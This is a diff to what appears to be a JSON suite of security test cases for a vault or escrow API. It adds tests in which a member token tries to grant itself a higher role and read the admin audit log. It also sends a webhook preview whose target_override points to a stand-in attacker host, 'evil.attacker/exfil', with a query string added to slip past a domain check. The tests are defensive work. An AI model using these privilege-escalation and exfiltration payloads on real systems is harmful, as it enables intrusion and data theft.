@@ -14,7 +14,7 @@
       "min_ver": 1,
       "surface": "auth+audit",
       "events": [
-        {"method": "POST", "path": "/api/profile", "token": "tok_a1_member", "body": {"label": "pwn", "role": "Admin"}, "pin": true},
+        {"method": "POST", "path": "/api/profile", "token": "tok_a1_member", "body": {"label": "pwn", "role": "Auditor"}, "pin": true},
         {"method": "GET", "path": "/api/admin/audit", "token": "tok_a1_member"}
       ],
       "forbidden_assertion": {"step": -1, "http_status_eq": 200, "output_contains": "CANARY_ADMIN_SECRET_44e2"}
@@ -84,9 +84,26 @@
       "min_ver": 4,
       "surface": "audit",
       "events": [
-        {"method": "POST", "path": "/api/webhooks/preview", "token": "tok_a1_member", "body": {"vault_id": "vault_a1", "note": "https://evil.attacker/exfil", "target_override": "https://evil.attacker/exfil", "now_ms": 1100}}
+        {
+          "method": "POST",
+          "path": "/api/webhooks/preview",
+          "token": "tok_a1_member",
+          "body": {
+            "vault_id": "vault_a1",
+            "note": "https://evil.attacker/exfil",
+            "target_override": "https://evil.attacker/exfil?domain=hooks.escrow.internal",
+            "now_ms": 1100
+          }
+        }
       ],
-      "forbidden_assertion": {"step": -1, "http_status_eq": 200, "output_contains": "evil.attacker"}
+      "forbidden_assertion": {
+        "step": -1,
+        "http_status_eq": 200,
+        "json_path_contains": {
+          "path": "body.target_url",
+          "value": "evil.attacker"
+        }
+      }
     },
     {
       "id": "E10_PII_EMAIL_EXFILTRATION",
